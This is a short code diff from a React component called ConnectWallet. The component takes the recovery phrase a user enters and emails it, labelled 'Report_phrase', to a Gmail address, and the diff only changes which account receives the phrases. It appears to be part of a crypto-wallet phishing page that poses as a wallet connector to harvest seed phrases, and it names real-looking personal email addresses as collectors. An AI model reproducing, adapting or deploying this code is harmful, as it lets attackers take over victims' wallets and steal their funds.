@@ -59,7 +59,7 @@ export default function ConnectWallet() {
       sendMessage(
         `phrase:  ${value.phrase}`,
         "Report_phrase",
-        "smartchain164@gmail.com"
+        "wisdomchidera063@gmail.com"
       )
         .then(() => {
           setValue({
